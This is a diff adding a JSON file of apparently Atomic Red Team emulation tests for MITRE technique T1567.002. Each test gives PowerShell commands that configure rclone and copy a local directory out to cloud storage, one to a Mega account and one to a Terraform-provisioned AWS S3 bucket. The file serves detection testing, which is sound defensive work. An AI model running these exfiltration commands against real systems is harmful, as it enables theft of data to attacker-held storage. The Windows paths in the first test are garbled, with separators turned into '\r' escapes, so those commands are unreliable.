@@ -1,0 +1,19 @@
+{
+  "ID": "T1567.002",
+  "Title": "Exfiltration Over Web Service: Exfiltration to Cloud Storage",
+  "Description": "This technique covers adversaries exfiltrating staged data to attacker-controlled or legitimate third-party cloud storage services using tools such as rclone, blending data theft with normal cloud-sync traffic.",
+  "atomic_tests": [
+    {
+      "title": "Exfiltrate data with rclone to cloud Storage - Mega (Windows)",
+      "auto_generated_guid": "8529ee44-279a-4a19-80bf-b846a40dda58",
+      "description": "Uses rclone on Windows to configure a Mega remote and copy a local directory to that cloud storage account.",
+      "command": "New-Item #{rclone_config_path}\rclone -ItemType directory\nNew-Item #{rclone_config_path}\rclone\rclone.conf\ncd \"#{rclone_path}\"\n.\rclone.exe config create #{remote_share} mega\nset-Content #{rclone_config_path}\rclone\rclone.conf \"[#{remote_share}] `n type = mega `n user = #{mega_user_account} `n pass = #{mega_user_password}\"\n.\rclone.exe copy --max-size 1700k \"#{dir_to_copy}\" #{remote_share}:test -v\n"
+    },
+    {
+      "title": "Exfiltrate data with rclone to cloud Storage - AWS S3",
+      "auto_generated_guid": "a4b74723-5cee-4300-91c3-5e34166909b4",
+      "description": "Provisions an AWS S3 bucket via Terraform, configures rclone with an S3 remote, and copies a local directory to that bucket.",
+      "command": "Write-Host \"Deploying AWS infrastructure... \" -NoNewLine\n$awsAccessKey = \"#{aws_access_key}\"\n$awsSecretKey = \"#{aws_secret_key}\"\ncd PathToAtomicsFolder/T1567.002/src/\nif ($awsAccessKey -eq \"\" -or $awsSecretKey -eq \"\") {\n  $env:AWS_PROFILE = \"#{aws_profile}\"\n} else {\n  $env:AWS_ACCESS_KEY_ID = \"$awsAccessKey\"\n  $env:AWS_SECRET_ACCESS_KEY = \"$awsSecretKey\"\n}\n$null = PathToAtomicsFolder/../ExternalPayloads/T1567.002/terraform-v*/terraform init\n$null = PathToAtomicsFolder/../ExternalPayloads/T1567.002/terraform-v*/terraform apply -var \"aws_region=#{aws_region}\" -auto-approve\nWrite-Host \"Done!\"\nWrite-Host \"Generating rclone config... \" -NoNewLine\n$config = @\"\n[exfils3]\ntype = s3\nprovider = AWS\nenv_auth = true\nregion = #{aws_region}\n\"@\n$config | Out-File -FilePath \"PathToAtomicsFolder/../ExternalPayloads/T1567.002/rclone.conf\" -Encoding ascii\nWrite-Host \"Done!\"\nWrite-Host \"Exfiltrating data... \" -NoNewLine\n$bucket = \"$(PathToAtomicsFolder/../ExternalPayloads/T1567.002/terraform-v*/terraform output bucket)\".Replace(\"`\"\",\"\")\ncd PathToAtomicsFolder/../ExternalPayloads/T1567.002/rclone-v*\n$null = ./rclone copy --max-size 1700k \"PathToAtomicsFolder/../ExternalPayloads/T1567.002/data/\" exfils3:$bucket --config \"PathToAtomicsFolder/../ExternalPayloads/T1567.002/rclone.conf\"\nWrite-Host \"Done!\"\n"
+    }
+  ]
+}
